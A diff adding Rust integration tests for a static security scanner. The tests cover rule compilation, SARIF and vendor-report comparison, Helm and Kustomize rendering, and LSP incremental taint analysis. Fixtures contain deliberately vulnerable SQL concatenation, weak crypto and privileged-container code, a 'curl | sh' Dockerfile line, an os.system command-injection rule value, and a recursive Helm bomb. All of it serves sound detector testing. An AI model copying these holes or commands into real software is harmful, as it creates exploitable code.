+    if !findings[0].Suppressed || findings[0].SuppressionJustification != "allowlisted enum table" {{ panic("suppression not ingested") }}
+    if len(findings[0].TraceFiles) == 0 {{ panic("trace_files empty") }}
+    ev := sarif.ExtractRunEvidence(doc)
+    if len(ev) != 1 || ev[0].Producer != "fouine" || ev[0].Outcome != sarif.RunOutcomeCompleted {{ panic(fmt.Sprintf("bad evidence: %+v", ev)) }}
+}}
+"#,
+            tmp_sarif.display().to_string()
+        );
+        let go_file = gate5_dir.join("verify_hibou_sarif.go");
+        fs::write(&go_file, go_prog).unwrap();
+        let output = Command::new("go")
+            .args(["run", go_file.to_str().unwrap()])
+            .current_dir(&hibou_root)
+            .output()
+            .expect("go run hibou sarif verifier");
+        let _ = fs::remove_dir_all(&gate5_dir);
+        assert!(
+            output.status.success(),
+            "Gate 5 failed: stdout={} stderr={}",
+            String::from_utf8_lossy(&output.stdout),
+            String::from_utf8_lossy(&output.stderr)
+        );
+    }
+}
+
+// ============================================================================
+// GATE 6 — Annotated Rules Verification, Real `chart/hibou` Helm Provenance & `fouine-bench`
+// ============================================================================
+
+#[test]
+fn gate6_rules_corpus_helm_hibou_chart_and_bench_compare() {
+    let root = workspace_root();
+
+    // 1. Verify first-party Apache-2.0 rules + annotated fixtures under `rules/`!
+    let rules_dir = root.join("rules");
+    let fixtures = load_workspace_files(&rules_dir).unwrap();
+    let yaml_docs: Vec<(String, String)> = fixtures
+        .iter()
+        .filter(|(p, s)| {
+            matches!(p.extension(), Some("yaml" | "yml"))
+                && (s.contains("apiVersion: fouine.hibou.dev/v1")
+                    || s.starts_with("rules:")
+                    || s.contains("\nrules:"))
+        })
+        .map(|(p, s)| (p.as_str().to_string(), s.clone()))
+        .collect();
+    let yaml_refs: Vec<(&str, &str)> = yaml_docs
+        .iter()
+        .map(|(p, s)| (p.as_str(), s.as_str()))
+        .collect();
+    let mut pack = CompiledRulePack::builtin_default();
+    if !yaml_refs.is_empty() {
+        let custom = CompiledRulePack::compile_yaml_documents(&yaml_refs).unwrap();
+        pack = pack.merge_rules(&custom);
+    }
+    let out = scan_workspace_in_memory(&fixtures, &pack, &ScanConfig::default());
+    let hits: DetSet<(RepoPath, String, u32)> = out
+        .findings
+        .iter()
+        .filter(|f| f.suppression.is_none())
+        .map(|f| {
+            (
+                f.path.clone(),
+                f.rule_id.as_str().to_string(),
+                f.region.start_line,
+            )
+        })
+        .collect();
+    let fixture_vec: Vec<(RepoPath, String)> = fixtures.into_iter().collect();
+    let report = evaluate_annotations(&fixture_vec, &hits);
+    assert!(
+        report.positive_assertions >= 6 && report.negative_assertions >= 4,
+        "expected rich annotated fixture suite, got {report:?}"
+    );
+    assert!(
+        report.is_ok(),
+        "Gate 6 rule fixture failures: {:?}",
+        report.failures
+    );
+
+    // 2. Render Hibou's REAL production Helm chart (`chart/hibou`) via `fouine-iac::helm`!
+    let hibou_chart = root.parent().unwrap().join("chart/hibou");
+    if hibou_chart.join("Chart.yaml").exists() {
+        let chart_files = load_workspace_files(&hibou_chart).unwrap();
+        let values_path = RepoPath::new("values.yaml").unwrap();
+        let values_src = chart_files
+            .get(&values_path)
+            .expect("chart/hibou/values.yaml");
+        let helpers: Vec<(RepoPath, &str)> = chart_files
+            .iter()
+            .filter(|(p, _)| p.as_str().ends_with(".tpl"))
+            .map(|(p, s)| (p.clone(), s.as_str()))
+            .collect();
+        let templates: Vec<(RepoPath, &str)> = chart_files
+            .iter()
+            .filter(|(p, _)| p.as_str().starts_with("templates/") && p.as_str().ends_with(".yaml"))
+            .map(|(p, s)| (p.clone(), s.as_str()))
+            .collect();
+        let rendered = render_helm_chart(
+            &HelmChartInput {
+                chart_name: "hibou".into(),
+                values_path,
+                values_source: values_src,
+                helpers,
+                templates,
+            },
+            FuelLimits::default(),
+        );
+        assert!(!rendered.is_empty());
+        let ok_count = rendered.iter().filter(|(_, r)| r.is_ok()).count();
+        assert_eq!(
+            ok_count,
+            rendered.len(),
+            "all chart/hibou templates must render cleanly"
+        );
+        assert!(
+            rendered.iter().any(|(_, r)| r
+                .as_ref()
+                .is_ok_and(|p| p.runs.iter().any(|(_, o)| o.value_origin.is_some()))),
+            "chart/hibou render must preserve values.yaml OriginSpan provenance"
+        );
+    }
+
+    // 3. Verify `fouine-bench` multi-vendor correlation & automated root-cause gap classifier!
+    let codeql_sarif = r#"{
+        "version": "2.1.0",
+        "runs": [{
+            "tool": {
+                "driver": { "name": "CodeQL", "rules": [] },
+                "extensions": [{
+                    "name": "codeql/java-queries",
+                    "rules": [{
+                        "id": "java/sql-injection",
+                        "properties": { "tags": ["external/cwe/cwe-089"] }
+                    }]
+                }]
+            },
+            "results": [{
+                "ruleId": "java/sql-injection",
+                "locations": [{ "physicalLocation": { "artifactLocation": { "uri": "src/main/java/com/acme/JdbcUserRepo.java" }, "region": { "startLine": 7 } } }]
+            }]
+        }]
+    }"#;
+    let sonar_json = r#"{
+        "issues": [
+            { "rule": "javasecurity:S3649", "component": "acme:src/main/java/com/acme/JdbcUserRepo.java", "textRange": { "startLine": 7 } },
+            { "rule": "javasecurity:S2755", "component": "acme:src/main/java/com/acme/XmlParser.java", "textRange": { "startLine": 12 } }
+        ]
+    }"#;
+    let veracode_xml = r#"<detailedreport><flaw cweid="89" sourcefilepath="src/main/java/com/acme" sourcefile="JdbcUserRepo.java" line="7" /></detailedreport>"#;
+    let ghas_json = r#"[{"rule":{"id":"java/sql-injection","tags":["external/cwe/cwe-089"]},"state":"open","most_recent_instance":{"location":{"path":"src/main/java/com/acme/JdbcUserRepo.java","start_line":7}}}]"#;
+
+    let corpus = polyglot_corpus();
+    let fouine_out = scan_workspace_in_memory(&corpus, &pack, &ScanConfig::default());
+    let cand = parse_sarif_observations(
+        "fouine",
+        &String::from_utf8(fouine_out.sarif.to_bytes().unwrap()).unwrap(),
+    )
+    .unwrap();
+    let supported_cwes: DetSet<u32> = pack
+        .rules
+        .iter()
+        .flat_map(|r| r.cwe_ids.iter().copied())
+        .collect();
+
+    let codeql_obs = parse_sarif_observations("codeql", codeql_sarif).unwrap();
+    let sonar_obs = parse_sonarqube_issues(sonar_json).unwrap();
+    let vera_obs = parse_veracode_xml(veracode_xml);
+    let ghas_obs = parse_ghas_alerts(ghas_json).unwrap();
+
+    let rep_codeql = compare_observations(
+        "codeql",
+        &cand,
+        &codeql_obs,
+        &fouine_out.units,
+        &supported_cwes,
+    );
+    assert_eq!(rep_codeql.matched.len(), 1);
+    assert!(rep_codeql.baseline_only.is_empty());
+
+    let rep_ghas =
+        compare_observations("ghas", &cand, &ghas_obs, &fouine_out.units, &supported_cwes);
+    assert_eq!(rep_ghas.matched.len(), 1);
+
+    let rep_vera = compare_observations(
+        "veracode",
+        &cand,
+        &vera_obs,
+        &fouine_out.units,
+        &supported_cwes,
+    );
+    assert_eq!(rep_vera.matched.len(), 1);
+
+    let rep_sonar = compare_observations(
+        "sonar",
+        &cand,
+        &sonar_obs,
+        &fouine_out.units,
+        &supported_cwes,
+    );
+    assert_eq!(rep_sonar.matched.len(), 1);
+    assert_eq!(rep_sonar.baseline_only.len(), 1);
+    assert_eq!(
+        rep_sonar.baseline_only[0].diagnosis,
+        GapDiagnosis::NoRuleForCwe
+    );
+
+    // 4. Verify `fouine rules compile` rejects `pattern-where-python` and Pillar CWE-1000 (`ADR-007 §3, §5`).
+    let bad_py = "rules:\n  - id: bad\n    languages: [python]\n    message: x\n    pattern-where-python: 'True'\n    metadata:\n      cwe: CWE-89\n";
+    assert!(CompiledRulePack::compile_yaml_documents(&[("bad.yaml", bad_py)]).is_err());
+
+    let bad_cwe = "apiVersion: fouine.hibou.dev/v1\nkind: SearchRule\nid: FJ999\nname: bad\ncwe: [CWE-1000]\nlanguages: [java]\npattern: foo()\n";
+    assert!(CompiledRulePack::compile_yaml_documents(&[("bad_cwe.yaml", bad_cwe)]).is_err());
+
+    let _ = Path::new(".");
+}
+
+// ============================================================================
+// OPENGREP CST MATCHER, KUSTOMIZE OVERLAYS, MAPSTRUCT & INCREMENTAL TREE::EDIT LSP
+// ============================================================================
+
+#[test]
+fn opengrep_cst_matcher_metavar_unification_and_prefilter_parity() {
+    let yaml = r#"rules:
+  - id: FJ327
+    languages: [java]
+    severity: ERROR
+    message: Weak RSA key size (< 2048 bits)
+    metadata:
+      cwe: "CWE-327: Use of a Broken or Risky Cryptographic Algorithm"
+    patterns:
+      - pattern: $GEN.initialize($BITS)
+      - metavariable-comparison:
+          comparison: $BITS < 2048
+      - focus-metavariable: $BITS
+  - id: FJ570
+    languages: [java]
+    severity: WARNING
+    message: Identical operand comparison ($X == $X)
+    metadata:
+      cwe: CWE-570
+    pattern: $X == $X
+  - id: FJ328
+    languages: [java]
+    severity: ERROR
+    message: Weak hash algorithm in MessageDigest.getInstance
+    metadata:
+      cwe: CWE-328
+    patterns:
+      - pattern: MessageDigest.getInstance($ALG)
+      - metavariable-regex:
+          metavariable: $ALG
+          regex: "^(MD5|SHA-?1)$"
+"#;
+
+    let custom = CompiledRulePack::compile_yaml_documents(&[("crypto.yaml", yaml)]).unwrap();
+    let pack = CompiledRulePack::builtin_default().merge_rules(&custom);
+
+    let mut files = DetMap::new();
+    files.insert(
+        RepoPath::new("src/Crypto.java").unwrap(),
+        r#"public class Crypto {
+    public void bad() throws Exception {
+        KeyPairGenerator kpg = KeyPairGenerator.getInstance("RSA");
+        kpg.initialize(1024);
+        kpg.initialize(4096);
+        MessageDigest.getInstance("MD5");
+        MessageDigest.getInstance("SHA-256");
+        if (x == x) { }
+        if (x == y) { }
+    }
+}
+"#
+        .into(),
+    );
+
+    let with_prefilter = scan_workspace_in_memory(
+        &files,
+        &pack,
+        &ScanConfig {
+            debug_disable_prefilter: false,
+            ..Default::default()
+        },
+    );
+    let without_prefilter = scan_workspace_in_memory(
+        &files,
+        &pack,
+        &ScanConfig {
+            debug_disable_prefilter: true,
+            ..Default::default()
+        },
+    );
+
+    // Gate 4 CST oracle: prefilter ON == prefilter OFF!
+    assert_eq!(with_prefilter.findings, without_prefilter.findings);
+
+    let ids: Vec<&str> = with_prefilter
+        .findings
+        .iter()
+        .map(|f| f.rule_id.as_str())
+        .collect();
+    assert_eq!(ids, vec!["FJ327", "FJ328", "FJ570"]);
+}
+
+#[test]
+fn kustomize_overlays_java_mapstruct_and_lsp_incremental_tree_edit() {
+    let pack = CompiledRulePack::builtin_default();
+    let mut files = DetMap::new();
+
+    // Kustomize overlay setting privileged: true on base Deployment
+    files.insert(
+        RepoPath::new("k8s/base/deployment.yaml").unwrap(),
+        r#"apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: web
+spec:
+  template:
+    spec:
+      containers:
+        - name: app
+          image: ghcr.io/hibouhq/web:1.0.0
+          securityContext:
+            privileged: false
+"#
+        .into(),
+    );
+    files.insert(
+        RepoPath::new("k8s/overlays/prod/patch.yaml").unwrap(),
+        r#"apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: web
+spec:
+  template:
+    spec:
+      containers:
+        - name: app
+          securityContext:
+            privileged: true
+"#
+        .into(),
+    );
+    files.insert(
+        RepoPath::new("k8s/overlays/prod/kustomization.yaml").unwrap(),
+        "resources:\n  - ../../base/deployment.yaml\npatchesStrategicMerge:\n  - patch.yaml\n"
+            .into(),
+    );
+
+    // Java MapStruct `@Mapper` DTO transfer across interface boundary without javac!
+    files.insert(
+        RepoPath::new("src/UserMapper.java").unwrap(),
+        "@Mapper\npublic interface UserMapper {\n    String toQuery(String raw);\n}\n".into(),
+    );
+    files.insert(
+        RepoPath::new("src/UserCtrl.java").unwrap(),
+        r#"@RestController
+public class UserCtrl {
+    private UserMapper mapper;
+    @GetMapping("/u")
+    public void get(@RequestParam String q) {
+        String mapped = mapper.toQuery(q);
+        stmt.executeQuery("SELECT * FROM users WHERE name = " + mapped);
+    }
+}
+"#
+        .into(),
+    );
+
+    let out = scan_workspace_in_memory(&files, &pack, &ScanConfig::default());
+    assert!(
+        out.findings.iter().any(|f| f.rule_id.as_str() == "FK001"),
+        "Kustomize overlay patch must trigger FK001"
+    );
+    assert!(
+        out.findings.iter().any(|f| f.rule_id.as_str() == "FJ089"),
+        "MapStruct @Mapper must propagate taint into SQL sink"
+    );
+
+    // Verify LSP incremental `Tree::edit` + unit memoization + code action snippet!
+    let mut lsp = LspServerState::new("file:///repo", None);
+    let p = RepoPath::new("src/UserCtrl.java").unwrap();
+    let src1 = files[&p].clone();
+    let d1 = lsp.did_open_or_change(p.clone(), src1.clone());
+    assert_eq!(lsp.stats.incremental_tree_edits, 0);
+    // Second identical edit hits memoized UnitFacts + exercises `Tree::edit`!
+    let d2 = lsp.did_open_or_change(p.clone(), src1);
+    assert_eq!(lsp.stats.incremental_tree_edits, 1);
+    assert_eq!(lsp.stats.unit_cache_hits, 1);
+    assert_eq!(d1, d2);
+    let action = lsp.suppression_code_action(&p, "FJ089", 6);
+    assert!(action["title"].as_str().unwrap().contains("FJ089"));
+}
+
+// ============================================================================
+// GATE 7 — Adversarial Robustness & Fuel-Bound Fuzzing (`ADR-011 Gate 7`)
+// ============================================================================
+
+#[test]
+fn gate7_adversarial_helm_bombs_corrupted_fpacks_and_mutated_sources() {
+    // 1. Helm bomb: infinite self-recursive `include` cycle MUST hit `SkipReason::ResourceLimit`!
+    let recursive_tpl =
+        r#"{{- define "bomb" -}}{{ include "bomb" . }}{{- end -}}{{ include "bomb" . }}"#;
+    let rendered = render_helm_chart(
+        &HelmChartInput {
+            chart_name: "bomb".into(),
+            values_path: RepoPath::new("values.yaml").unwrap(),
+            values_source: "a: 1\n",
+            helpers: Vec::new(),
+            templates: vec![(RepoPath::new("templates/bomb.yaml").unwrap(), recursive_tpl)],
+        },
+        FuelLimits::default(),
+    );
+    assert_eq!(rendered.len(), 1);
+    assert_eq!(
+        rendered[0].1,
+        Err(fouine_core::SkipReason::ResourceLimit),
+        "recursive Helm include bomb must terminate cleanly with SkipReason::ResourceLimit"
+    );
+
+    // 2. Corrupted / bit-flipped / bogus-length `.fpack` payloads -> NEVER panic, NEVER OOM!
+    let mut valid_entries = fouine_cache::PackEntries::new();
+    valid_entries.insert(fouine_cache::object_digest(b"hello"), b"hello".to_vec());
+    let valid_pack = fouine_cache::Fpack::encode_zstd(valid_entries).unwrap();
+
+    for i in 0..valid_pack.len() {
+        let mut mutated = valid_pack.clone();
+        mutated[i] ^= 0x5A;
+        assert!(fouine_cache::Fpack::decode(&mutated).is_err());
+    }
+    // Truncated prefixes + bogus entry_count = u32::MAX
+    for cut in 0..valid_pack.len() {
+        assert!(fouine_cache::Fpack::decode(&valid_pack[..cut]).is_err());
+    }
+    let mut bogus_hdr = vec![0u8; 64];
+    bogus_hdr[..4].copy_from_slice(b"FPK1");
+    bogus_hdr[8..12].copy_from_slice(&u32::MAX.to_be_bytes());
+    assert!(fouine_cache::Fpack::decode(&bogus_hdr).is_err());
+
+    // 3. Adversarial YAML / regex rule compiler inputs -> clean Err, zero panics!
+    let bad_yamls = [
+        "",
+        ":::not yaml:::",
+        "rules: [123, null, {}]",
+        "rules:\n  - id: r1\n    languages: [java]\n    pattern-regex: '(((('\n    metadata:\n      cwe: CWE-89\n",
+        "rules:\n  - id: r2\n    languages: [python]\n    pattern-where-python: '__import__(\"os\").system(\"id\")'\n    metadata:\n      cwe: CWE-89\n",
+    ];
+    for (idx, body) in bad_yamls.iter().enumerate() {
+        assert!(
+            CompiledRulePack::compile_yaml_documents(&[(&format!("bad_{idx}.yaml"), body)])
+                .is_err()
+        );
+    }
+
+    // 4. Malformed / truncated syntax across ALL 5 languages + IaC -> zero panics!
+    let pack = CompiledRulePack::builtin_default();
+    let broken_snippets = [
+        ("bad.java", "class A { void f( { if (((( stmt.executeQuery("),
+        ("bad.go", "package p\nfunc f( { := := db.Query("),
+        ("bad.rs", "fn f(x: &mut [ { let a = format!(\"{{{{{{{"),
+        (
+            "bad.ts",
+            "export const f = ({a, ... => `unterminated ${exec(",
+        ),
+        ("bad.py", "def f(:\n  if:\n    cursor.execute(f\"{{"),
+        ("bad.tf", "resource \"aws_s3_bucket\" \"b\" { {{{{{ "),
+        ("Dockerfile", "FROM \nRUN curl | sh\nUSER\nARG"),
+        ("bad.yaml", "apiVersion: v1\nkind: Pod\n\t\t: [unclosed"),
+    ];
+    let mut bad_ws = DetMap::new();
+    for (p, s) in broken_snippets {
+        bad_ws.insert(RepoPath::new(p).unwrap(), s.to_string());
+    }
+    let _ = scan_workspace_in_memory(&bad_ws, &pack, &ScanConfig::default());
+}
+
+#[test]
+fn reverse_cone_lsp_dynamic_opengrep_taint_rust_cfg_tf_locals_and_subchart_boundary() {
+    // 1. True reverse-caller cone incremental LSP on a 50-file workspace (`ADR-009`):
+    let mut lsp = LspServerState::new("file:///repo", None);
+    for i in 0..50 {
+        let p = RepoPath::new(format!("src/Unrelated{i:02}.java")).unwrap();
+        lsp.buffers.insert(
+            p,
+            format!("public class Unrelated{i:02} {{ public int f{i}(int x) {{ return x; }} }}\n"),
+        );
+    }
+    let helper_p = RepoPath::new("src/Helper.java").unwrap();
+    let ctrl_p = RepoPath::new("src/Ctrl.java").unwrap();
+    lsp.buffers.insert(
+        helper_p.clone(),
+        "public class Helper { public static String pass(String s) { return s; } }\n".into(),
+    );
+    lsp.buffers.insert(
+        ctrl_p.clone(),
+        "@RestController\npublic class Ctrl {\n  @GetMapping(\"/a\")\n  public void go(@RequestParam String id) {\n    String v = Helper.pass(id);\n    stmt.executeQuery(\"SELECT * FROM t WHERE id = \" + v);\n  }\n}\n".into(),
+    );
+
+    // Initial full save populates summaries for all 52 files.
+    let d0 = lsp.did_save(&ctrl_p);
+    assert_eq!(d0[&ctrl_p].len(), 1);
+    assert!(lsp.stats.last_cone_recomputed_callables >= 52);
+
+    // Comment-only edit on Helper -> 0 callables recomputed (early cutoff)!
+    lsp.buffers.insert(
+        helper_p.clone(),
+        "// added doc comment\npublic class Helper { public static String pass(String s) { return s; } }\n".into(),
+    );
+    let _ = lsp.did_save(&helper_p);
+    assert_eq!(
+        lsp.stats.last_cone_recomputed_callables, 0,
+        "comment-only edit must recompute 0 callables via SpanTable separation"
+    );
+
+    // Semantic edit on Helper (sanitize!) -> ONLY Helper + Ctrl (2 callables) recomputed, NOT the 50 unrelated files!
+    lsp.buffers.insert(
+        helper_p.clone(),
+        "public class Helper { public static String pass(String s) { return Integer.parseInt(s); } }\n".into(),
+    );
+    let d2 = lsp.did_save(&helper_p);
+    assert_eq!(
+        lsp.stats.last_cone_recomputed_callables, 2,
+        "only Helper + reverse-caller Ctrl should be recomputed, leaving 50 unrelated files untouched"
+    );
+    assert!(
+        d2[&ctrl_p].is_empty(),
+        "sanitized Helper must clear Ctrl finding"
+    );
+
+    // 2. Dynamic user-authored OpenGrep `mode: taint` YAML + typed metavar `(HttpServletRequest $REQ)`
+    let taint_yaml = r#"rules:
+  - id: FJ901
+    mode: taint
+    languages: [java]
+    severity: ERROR
+    message: Custom dynamic taint flow from customSource to customSink
+    metadata:
+      cwe: CWE-89
+    pattern-sources:
+      - pattern: customSource((HttpServletRequest $REQ))
+    pattern-sanitizers:
+      - pattern: customClean($X)
+    pattern-sinks:
+      - pattern: customDangerSink($Y)
+"#;
+    let custom = CompiledRulePack::compile_yaml_documents(&[("taint.yaml", taint_yaml)]).unwrap();
+    let pack = CompiledRulePack::builtin_default().merge_rules(&custom);
+    let mut t_ws = DetMap::new();
+    t_ws.insert(
+        RepoPath::new("src/Custom.java").unwrap(),
+        r#"public class Custom {
+    void bad(HttpServletRequest req) {
+        String x = customSource(req);
+        customDangerSink(x);
+    }
+    void good(HttpServletRequest req) {
+        String y = customSource(req);
+        y = customClean(y);
+        customDangerSink(y);
+    }
+}
+"#
+        .into(),
+    );
+    let t_out = scan_workspace_in_memory(&t_ws, &pack, &ScanConfig::default());
+    let fj901: Vec<_> = t_out
+        .findings
+        .iter()
+        .filter(|f| f.rule_id.as_str() == "FJ901")
+        .collect();
+    assert_eq!(
+        fj901.len(),
+        1,
+        "dynamic OpenGrep taint must match bad() and ignore sanitized good()"
+    );
+    assert_eq!(fj901[0].region.start_line, 4);
+
+    // 3. Rust multi-block `if`/`else` must-sanitize + Terraform `locals` + Helm `subchart_missing`!
+    let mut mixed = DetMap::new();
+    mixed.insert(
+        RepoPath::new("src/branch.rs").unwrap(),
+        r#"fn handler(Query(mut id): Query<String>, flag: bool) {
+    if flag {
+        id = id.parse::<i64>().unwrap();
+    }
+    sqlx::raw_sql(format!("SELECT * FROM t WHERE id = {}", id));
+}
+"#
+        .into(),
+    );
+    mixed.insert(
+        RepoPath::new("infra/locals.tf").unwrap(),
+        "locals {\n  open_cidr = \"0.0.0.0/0\"\n}\nresource \"aws_security_group_rule\" \"s\" {\n  cidr_blocks = [local.open_cidr]\n}\n".into(),
+    );
+    mixed.insert(
+        RepoPath::new("chart/Chart.yaml").unwrap(),
+        "apiVersion: v2\nname: app\nversion: 0.1.0\ndependencies:\n  - name: postgresql\n    version: 15.0.0\n".into(),
+    );
+    mixed.insert(
+        RepoPath::new("chart/templates/cm.yaml").unwrap(),
+        "apiVersion: v1\nkind: ConfigMap\nmetadata:\n  name: app\n".into(),
+    );
+
+    let m_out = scan_workspace_in_memory(
+        &mixed,
+        &CompiledRulePack::builtin_default(),
+        &ScanConfig::default(),
+    );
+    assert!(
+        m_out.findings.iter().any(|f| f.rule_id.as_str() == "FR089"),
+        "Rust single-branch sanitizer must preserve taint after merge (must-sanitize)"
+    );
+    assert!(
+        m_out.findings.iter().any(|f| f.rule_id.as_str() == "FH001"),
+        "Terraform local.open_cidr must trigger FH001"
+    );
+    assert!(
+        m_out.notifications.iter().any(|n| matches!(
+            n,
+            fouine_sarif::ScanNotification::BoundaryUnresolved { descriptor_id, .. }
+                if descriptor_id == "fouine.boundary.subchart_missing"
+        )),
+        "Missing Helm subchart must emit fouine.boundary.subchart_missing"
+    );
+}
